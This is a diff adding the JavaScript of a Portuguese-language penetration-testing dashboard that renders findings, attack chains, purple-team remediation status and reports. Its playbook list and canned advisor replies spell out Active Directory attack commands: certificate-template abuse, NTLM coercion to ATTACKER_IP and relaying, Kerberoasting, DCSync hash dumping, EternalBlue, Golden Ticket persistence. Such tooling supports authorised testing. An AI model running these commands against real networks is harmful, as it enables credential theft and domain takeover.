+    </div>` : ''}`;
+  panel.scrollIntoView({behavior:'smooth'});
+}
+
+// Vuln filter
+document.getElementById('vuln-filters')?.addEventListener('click', (e) => {
+  if (!e.target.classList.contains('filter-btn')) return;
+  document.querySelectorAll('#vuln-filters .filter-btn').forEach(b => b.classList.remove('active'));
+  e.target.classList.add('active');
+  const sev = e.target.dataset.sev;
+  const rows = document.querySelectorAll('#vuln-table tr');
+  rows.forEach(row => {
+    if (sev === 'all') { row.style.display = ''; return; }
+    const badge = row.querySelector('.sev-badge');
+    row.style.display = (badge && badge.textContent.toLowerCase() === sev) ? '' : 'none';
+  });
+});
+
+// ═══════════════ EXPLOITATION ═══════════════
+async function loadExploit() {
+  const chains = await api(`/engagements/${EID}/attack-chains`);
+  CHAINS = Array.isArray(chains) ? chains : [];
+  renderExploit();
+}
+
+function renderExploit() {
+  renderKillchain('exploit-killchain');
+  const narrative = generateNarrative();
+  document.getElementById('attack-narrative').innerHTML = narrative;
+
+  const container = document.getElementById('attack-chains');
+  if (!CHAINS.length && FINDINGS.length) {
+    // Auto-generate chains from findings
+    CHAINS = [{
+      id: 1, name: 'Cadeia Principal de Ataque',
+      steps: FINDINGS.slice(0, 8).map((f, i) => ({
+        step: i + 1,
+        phase: ['Reconnaissance','Weaponization','Delivery','Exploitation','Installation','C2','Actions on Objectives'][Math.min(6, i)],
+        description: f.title,
+        command: f.tool_used ? `${f.tool_used} → ${f.target}` : '',
+        output: (f.evidence || '').substring(0, 500),
+        success: true
+      }))
+    }];
+  }
+  if (!CHAINS.length) { container.innerHTML = '<div class="empty-state"><p>Sem cadeias de ataque</p></div>'; return; }
+
+  container.innerHTML = CHAINS.map((ch, ci) => `
+    <div class="chain-card">
+      <div class="chain-header" onclick="toggleChain(${ci})">
+        <div>
+          <span style="font-weight:700;font-size:14px">${esc(ch.name||'Chain #'+(ci+1))}</span>
+          <span style="color:var(--tx2);font-size:12px;margin-left:10px">${(ch.steps||[]).length} passos</span>
+        </div>
+        <span style="color:var(--tx2)">▸</span>
+      </div>
+      <div class="chain-body" id="chain-body-${ci}">
+        ${(ch.steps||[]).map(s => `
+          <div class="exploit-step">
+            <div class="num">${s.step||'?'}</div>
+            <div class="content">
+              <div class="phase">${esc(s.phase||'')}</div>
+              <div class="desc">${esc(s.description||'')}</div>
+              ${s.command ? `<div class="terminal"><div class="header"><span>Comando</span><span class="${s.success?'success':'fail'}">${s.success?'SUCCESS':'FAILED'}</span></div><div class="body"><span class="cmd">$ ${esc(s.command)}</span>${s.output?'\n'+esc(s.output):''}</div></div>` : ''}
+            </div>
+          </div>`).join('')}
+      </div>
+    </div>`).join('');
+
+  // Timeline
+  const timelineItems = [];
+  CHAINS.forEach(ch => (ch.steps||[]).forEach(s => timelineItems.push(s)));
+  document.getElementById('exploit-timeline').innerHTML = timelineItems.length ? timelineItems.map(s => `
+    <div class="timeline-item">
+      <span class="time" style="min-width:80px">${esc(s.phase||'')}</span>
+      <span class="dot" style="background:${s.success?'var(--green)':'var(--ltred)'}"></span>
+      <span class="text">${esc(s.description||'')} ${s.success?'✓':'✗'}</span>
+    </div>`).join('') : '<div class="empty-state"><p>Sem atividade</p></div>';
+}
+
+function toggleChain(i) {
+  const body = document.getElementById('chain-body-' + i);
+  body.classList.toggle('open');
+}
+
+function generateNarrative() {
+  if (!FINDINGS.length) return '<span style="color:var(--tx2)">Sem dados para gerar narrativa.</span>';
+  const c = countSev();
+  return `O assessment identificou <strong style="color:var(--ltred)">${FINDINGS.length} achados</strong>, dos quais
+    <strong style="color:var(--ltred)">${c.critical} são de severidade crítica</strong> e
+    <strong style="color:var(--orange)">${c.high} de severidade alta</strong>.
+    Os testes demonstraram caminhos de ataque capazes de comprometer a infraestrutura avaliada,
+    partindo de acesso inicial com credenciais de baixo privilégio até o comprometimento de ativos críticos.
+    A postura de risco requer remediação imediata dos vetores críticos, seguida de hardening estruturado e reteste.`;
+}
+
+// ═══════════════ PURPLE TEAM ═══════════════
+async function loadPurple() {
+  renderPurple();
+}
+
+function renderPurple() {
+  const total = FINDINGS.length || 1;
+  const corrected = FINDINGS.filter(f => f.purple_team?.correction_status === 'done').length;
+  const mitigated = FINDINGS.filter(f => f.purple_team?.mitigation_status === 'done').length;
+  const detected = FINDINGS.filter(f => f.purple_team?.detection_status === 'done').length;
+
+  const pctCorr = Math.round(corrected / total * 100);
+  const pctMit = Math.round(mitigated / total * 100);
+  const pctDet = Math.round(detected / total * 100);
+
+  document.getElementById('pt-progress').innerHTML = [
+    {pct:pctCorr, l:'Correção', c:'var(--green)'},
+    {pct:pctMit, l:'Mitigação', c:'var(--yellow)'},
+    {pct:pctDet, l:'Detecção', c:'var(--blue)'},
+  ].map(p => `
+    <div class="pt-box">
+      <div class="pct" style="color:${p.c}">${p.pct}%</div>
+      <div class="lbl">${p.l}</div>
+      <div class="progress-bar"><div class="fill" style="width:${p.pct}%;background:${p.c}"></div></div>
+    </div>`).join('');
+
+  const tbody = document.getElementById('pt-table');
+  if (!FINDINGS.length) { tbody.innerHTML = '<tr><td colspan="7"><div class="empty-state"><p>Sem achados</p></div></td></tr>'; return; }
+
+  tbody.innerHTML = FINDINGS.map((f,i) => {
+    const pt = f.purple_team || {};
+    const statusIcon = (s) => s === 'done' ? '<span class="pill pill-green">✓</span>' : s === 'in_progress' ? '<span class="pill pill-yellow">⏳</span>' : '<span class="pill pill-red">✗</span>';
+    return `<tr onclick="showPTDetail(${i})" style="cursor:pointer">
+      <td class="mono" style="font-size:11px">${f.id?('VULN-'+String(f.id).padStart(3,'0')):'—'}</td>
+      <td style="font-size:12px">${esc(f.title)}</td>
+      <td style="text-align:center">${statusIcon(pt.correction_status)}</td>
+      <td style="text-align:center">${statusIcon(pt.mitigation_status)}</td>
+      <td style="text-align:center">${statusIcon(pt.detection_status)}</td>
+      <td class="mono" style="font-size:11px">${esc(pt.protocol||'—')}</td>
+      <td style="font-size:11px">${esc(pt.recommended_tech||'—')}</td>
+    </tr>`;
+  }).join('');
+}
+
+function showPTDetail(i) {
+  const f = FINDINGS[i]; if (!f) return;
+  const pt = f.purple_team || {};
+  const panel = document.getElementById('pt-detail');
+  panel.classList.add('open');
+  panel.innerHTML = `
+    <button class="close-btn" onclick="this.parentElement.classList.remove('open')">✕</button>
+    <h3 style="margin-bottom:12px;font-size:14px;color:var(--tx0)">${esc(f.title)}</h3>
+    <div class="section-title">Protocolo Vulnerável</div>
+    <div style="font-size:12px;color:var(--tx1)">${esc(pt.protocol||'N/A')}</div>
+    <div class="section-title">Correção Definitiva</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6">${esc(pt.correction||'Correção não documentada')}</div>
+    <div class="section-title">Oportunidade de Mitigação</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6">${esc(pt.mitigation||'Mitigação não documentada')}</div>
+    <div class="section-title">Oportunidade de Detecção</div>
+    <div style="font-size:12px;color:var(--tx1);line-height:1.6">${esc(pt.detection||'Detecção não documentada')}</div>
+    <div class="section-title">Tecnologia Recomendada</div>
+    <div style="font-size:12px;color:var(--tx1)">${esc(pt.recommended_tech||'N/A')}</div>`;
+  panel.scrollIntoView({behavior:'smooth'});
+}
+
+// ═══════════════ REPORTS ═══════════════
+let selectedReportType = 'executive';
+document.querySelectorAll('.report-opt').forEach(el => {
+  el.addEventListener('click', () => {
+    document.querySelectorAll('.report-opt').forEach(o => o.classList.remove('selected'));
+    el.classList.add('selected');
+    selectedReportType = el.dataset.type;
+  });
+});
+
+async function generateReport() {
+  if (!EID) return;
+  document.getElementById('report-preview').innerHTML = '<div style="text-align:center;padding:40px;color:var(--tx2)">Gerando relatório...</div>';
+  let endpoint;
+  if (selectedReportType === 'full') {
+    endpoint = `/engagements/${EID}/report-v2`;
+  } else {
+    endpoint = `/engagements/${EID}/report`;
+  }
+  try {
+    const resp = await fetch('/api' + endpoint, { headers: { 'Authorization': 'Bearer ' + TOKEN } });
+    if (resp.ok) {
+      const html = await resp.text();
+      document.getElementById('report-preview').innerHTML = html;
+    } else {
+      document.getElementById('report-preview').innerHTML = '<div style="text-align:center;padding:40px;color:var(--tx2)">Erro ao gerar relatório (HTTP ' + resp.status + ')</div>';
+    }
+  } catch(e) {
+    document.getElementById('report-preview').innerHTML = '<div style="text-align:center;padding:40px;color:var(--ltred)">Erro de conexão: ' + esc(e.message) + '</div>';
+  }
+}
+
+function downloadReport() {
+  const content = document.getElementById('report-preview').innerHTML;
+  if (!content || content.includes('empty-state')) return;
+  const html = `<!DOCTYPE html><html><head><meta charset="utf-8"><title>Relatório ${selectedReportType} — Gideão Alto Test</title>
+    <style>body{font-family:'Segoe UI',sans-serif;margin:40px;color:#1a1a1a;line-height:1.6}</style></head><body>${content}</body></html>`;
+  const blob = new Blob([html], {type:'text/html'});
+  const a = document.createElement('a'); a.href = URL.createObjectURL(blob);
+  a.download = `Gideao_Report_${selectedReportType}_${new Date().toISOString().split('T')[0]}.html`;
+  a.click(); URL.revokeObjectURL(a.href);
+}
+
+// ═══════════════ AI ADVISOR ═══════════════
+async function aiSend() {
+  const input = document.getElementById('ai-input');
+  const msg = input.value.trim(); if (!msg) return;
+  input.value = '';
+  addAIMsg(msg, 'user');
+  addAIMsg('Analisando...', 'bot');
+  const result = await api(`/engagements/${EID}/ai/chat`, {method:'POST', body: JSON.stringify({message: msg})});
+  const msgs = document.getElementById('ai-messages');
+  msgs.lastElementChild.remove(); // Remove "Analisando..."
+  if (result?.response) { addAIMsg(result.response, 'bot'); }
+  else { addAIMsg(generateLocalAIResponse(msg), 'bot'); }
+}
+
+async function aiSuggest() {
+  addAIMsg('Sugerindo próximos passos...', 'bot');
+  const result = await api(`/engagements/${EID}/ai/suggest-next`);
+  const msgs = document.getElementById('ai-messages');
+  msgs.lastElementChild.remove();
+  if (result?.suggestions) { addAIMsg(result.suggestions, 'bot'); }
+  else {
+    const c = countSev();
+    addAIMsg(generateLocalSuggestion(), 'bot');
+  }
+}
+
+function addAIMsg(text, type) {
+  const msgs = document.getElementById('ai-messages');
+  const div = document.createElement('div');
+  div.className = 'ai-msg ' + type;
+  div.textContent = text;
+  msgs.appendChild(div);
+  msgs.scrollTop = msgs.scrollHeight;
+}
+
+function generateLocalAIResponse(msg) {
+  const lower = msg.toLowerCase();
+  if (lower.includes('adcs') || lower.includes('certificat')) return 'ADCS ESC1-ESC8 são vetores críticos. Use certipy para enumerar templates vulneráveis: certipy find -u USER -p PASS -dc-ip DC_IP -vulnerable. Templates com EnrolleeSuppliesSubject habilitado (ESC1) permitem escalada direta para Domain Admin.';
+  if (lower.includes('lateral') || lower.includes('movimento')) return 'Para movimento lateral, considere: 1) Pass-the-Hash com secretsdump.py, 2) WMI via wmiexec.py, 3) PSExec se SMB Signing estiver desabilitado, 4) NTLM Relay se houver hosts sem signing. Use CrackMapExec para validar acessos.';
+  if (lower.includes('privil') || lower.includes('escalad')) return 'Vetores de escalada: 1) Kerberoasting (GetUserSPNs.py), 2) AS-REP Roasting (GetNPUsers.py), 3) ADCS misconfiguration, 4) Unconstrained Delegation, 5) DCSync via contas com Replication rights. BloodHound mapeia os caminhos automaticamente.';
+  if (lower.includes('persist')) return 'Técnicas de persistência: 1) Golden Ticket (krbtgt hash), 2) Silver Ticket (service accounts), 3) Skeleton Key (mimikatz), 4) DCShadow, 5) Certificados via ADCS. Sempre documente para o relatório e reverta após o teste.';
+  return `Com base nos ${FINDINGS.length} achados identificados e ${countSev().critical} críticos, recomendo focar na exploração dos vetores de maior impacto primeiro. Detalhe o cenário específico para orientação mais precisa.`;
+}
+
+function generateLocalSuggestion() {
+  const c = countSev();
+  const steps = [];
+  if (c.critical > 0) steps.push('1. Explorar e documentar os ' + c.critical + ' achados críticos com evidência de comprometimento');
+  steps.push('2. Mapear cadeias de ataque completas (do acesso inicial ao Domain Admin)');
+  steps.push('3. Testar movimento lateral entre segmentos de rede');
+  steps.push('4. Verificar escalada de privilégio via ADCS, Kerberoasting ou DCSync');
+  steps.push('5. Documentar defesas que funcionaram (EDR, MFA, segmentação)');
+  steps.push('6. Gerar relatório executivo com impacto ao negócio');
+  return 'Próximos passos sugeridos:\n\n' + steps.join('\n');
+}
+
+// AI Context
+function updateAIContext() {
+  document.getElementById('ai-context').innerHTML = `
+    <div style="display:grid;gap:6px">
+      <div><strong>Engajamento:</strong> #${EID||'—'}</div>
+      <div><strong>Hosts:</strong> ${HOSTS.length}</div>
+      <div><strong>Achados:</strong> ${FINDINGS.length} (${countSev().critical} críticos)</div>
+      <div><strong>Tarefas:</strong> ${TASKS.length}</div>
+      <div><strong>Cadeias:</strong> ${CHAINS.length}</div>
+    </div>`;
+}
+
+// Playbooks
+const PLAYBOOKS = [
+  {name:'ADCS ESC1 — Template Misconfiguration', steps:[
+    'certipy find -u USER -p PASS -dc-ip DC_IP -vulnerable -stdout',
+    'certipy req -u USER -p PASS -ca CA_NAME -template TEMPLATE -upn Administrator@DOMAIN -dc-ip DC_IP -target CA_IP',
+    'certipy auth -pfx administrator.pfx -dc-ip DC_IP',
+    'secretsdump.py -hashes :NTHASH DOMAIN/Administrator@DC_IP -just-dc-ntlm'
+  ]},
+  {name:'ADCS ESC8 — NTLM Relay to Web Enrollment', steps:[
+    'certipy find -u USER -p PASS -dc-ip DC_IP -vulnerable',
+    'sudo iptables -t nat -A PREROUTING -p tcp --dport 445 -j REDIRECT --to-port 8445',
+    'ntlmrelayx.py --target http://CA_IP/certsrv/certfnsh.asp --adcs --template DomainController',
+    'python3 PetitPotam.py -u USER -p PASS -d DOMAIN ATTACKER_IP DC_IP',
+    'certipy auth -pfx DC$.pfx -dc-ip DC_IP'
+  ]},
+  {name:'PetitPotam — NTLM Coercion', steps:[
+    'python3 PetitPotam.py -u USER -p PASS -d DOMAIN ATTACKER_IP TARGET_IP',
+    '# Se retornar "Attack worked!" → host coercível',
+    '# Combinar com ntlmrelayx para relay'
+  ]},
+  {name:'Kerberoasting', steps:[
+    'GetUserSPNs.py DOMAIN/USER:PASS -dc-ip DC_IP -request -outputfile kerberoast.txt',
+    'hashcat -m 13100 kerberoast.txt wordlist.txt --force'
+  ]},
+  {name:'AS-REP Roasting', steps:[
+    'GetNPUsers.py DOMAIN/ -usersfile users.txt -dc-ip DC_IP -format hashcat -outputfile asrep.txt',
+    'hashcat -m 18200 asrep.txt wordlist.txt --force'
+  ]},
+  {name:'DCSync', steps:[
+    'secretsdump.py DOMAIN/USER:PASS@DC_IP -just-dc-ntlm',
+    '# Requer permissões DS-Replication-Get-Changes e DS-Replication-Get-Changes-All'
+  ]},
+  {name:'EternalBlue (MS17-010)', steps:[
+    'nmap -sV -p 445 --script=smb-vuln-ms17-010 TARGET_IP',
+    '# Se vulnerável: msfconsole → use exploit/windows/smb/ms17_010_eternalblue'
+  ]},
+  {name:'SMB Relay (sem Signing)', steps:[
+    'crackmapexec smb RANGE --gen-relay-list relay_targets.txt',
+    'ntlmrelayx.py -tf relay_targets.txt -smb2support',
+    '# Esperar ou induzir autenticação NTLM para o atacante'
+  ]},
+  {name:'BloodHound Collection', steps:[
+    'bloodhound-python -u USER -p PASS -d DOMAIN -dc DC_IP -c All',
+    '# Importar JSONs no BloodHound CE',
+    '# Consultar: MATCH p=shortestPath((n)-[*1..]->(m:Group {name:"DOMAIN ADMINS@DOMAIN"})) RETURN p'
+  ]},
+  {name:'PrinterBug / SpoolSample', steps:[
+    'python3 printerbug.py DOMAIN/USER:PASS@TARGET_IP ATTACKER_IP',
+    '# Coerção via MS-RPRN — combinar com ntlmrelayx'
+  ]},
+];
+
+function renderPlaybooks() {
+  document.getElementById('playbooks').innerHTML = PLAYBOOKS.map((pb, i) => `
+    <div class="playbook-item">
+      <div class="playbook-header" onclick="togglePlaybook(${i})">
+        <span>${esc(pb.name)}</span><span style="color:var(--tx2)">▸</span>
+      </div>
+      <div class="playbook-body" id="playbook-${i}">
+        ${pb.steps.map((s,si) => `<div style="margin:4px 0"><strong style="color:var(--red)">Passo ${si+1}:</strong><br><code>${esc(s)}</code></div>`).join('')}
+      </div>
+    </div>`).join('');
+}
+
+function togglePlaybook(i) {
+  document.getElementById('playbook-' + i).classList.toggle('open');
+}
+
+// ═══════════════ UTILS ═══════════════
+function esc(s) { if (!s) return ''; const d = document.createElement('div'); d.textContent = String(s); return d.innerHTML; }
+
+// ═══════════════ INIT ═══════════════
+(function init() {
+  if (TOKEN) { showApp(); }
+  renderPlaybooks();
+  updateAIContext();
+})();
+</script>
+</body>
+</html>
